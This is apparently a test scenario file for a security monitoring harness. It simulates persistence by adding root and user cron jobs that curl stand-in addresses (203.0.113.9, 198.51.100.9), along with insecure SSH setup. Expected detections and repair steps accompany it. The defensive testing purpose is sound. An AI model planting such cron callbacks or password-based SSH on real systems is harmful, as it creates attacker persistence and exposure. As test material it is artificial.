@@ -1,0 +1,58 @@
+# The jobs only fetch a fake documentation address to /dev/null (and fail); they run at the next minute boundary so the hold is long enough for one run.
+id = "sec-suspicious-cron-added"
+title = "A new cron.d job and a new user crontab that call out to a fake address"
+target = "vm"
+category = "security"
+time_limit_s = 300
+hold_seconds = 5
+baseline_seconds = 10
+
+[expected]
+playbook = "suspicious_cron"
+
+[[expected.detection]]
+source = "journal"
+template_hint = '(pgalice) REPLACE (pgalice)'
+
+[[expected.detection]]
+source = "journal"
+template_hint = '203.0.113.9/pg-update.sh)'
+
+[setup]
+steps = [
+  '''
+export DEBIAN_FRONTEND=noninteractive
+useradd --create-home --shell /bin/bash pgalice
+echo 'pgalice:synthetic-password-not-used-1' | chpasswd
+install -d -m 700 -o pgalice -g pgalice /home/pgalice/.ssh
+ssh-keygen -q -t ed25519 -N '' -C pg-alice-EXAMPLE -f /var/tmp/pg-alice-key
+install -m 600 -o pgalice -g pgalice /var/tmp/pg-alice-key.pub /home/pgalice/.ssh/authorized_keys
+printf 'PasswordAuthentication yes\n' > /etc/ssh/sshd_config.d/00-pg-alice.conf
+systemctl reload ssh
+sysctl -qw net.ipv4.conf.all.rp_filter=0 net.ipv4.conf.lo.rp_filter=0
+  ''',
+]
+
+[inject]
+steps = [
+  '''
+printf '* * * * * root /usr/bin/curl -fsS --max-time 2 -o /dev/null http://203.0.113.9/pg-update.sh\n' > /etc/cron.d/pg-update
+chmod 644 /etc/cron.d/pg-update
+su -s /bin/bash pgalice -c "printf '* * * * * /usr/bin/curl -fsS --max-time 2 -o /dev/null http://198.51.100.9/pg-agent\\n' | crontab -"
+sleep 75
+  
+  ''',
+]
+
+[repair]
+steps = [
+  '''
+rm -f /etc/cron.d/pg-update
+crontab -u pgalice -r || true
+
+rm -f /etc/ssh/sshd_config.d/00-pg-alice.conf /var/tmp/pg-alice-key /var/tmp/pg-alice-key.pub /var/tmp/pg-evil-key /var/tmp/pg-evil-key.pub
+systemctl reload ssh
+pkill -u pgalice || true
+userdel --remove pgalice || true
+  ''',
+]
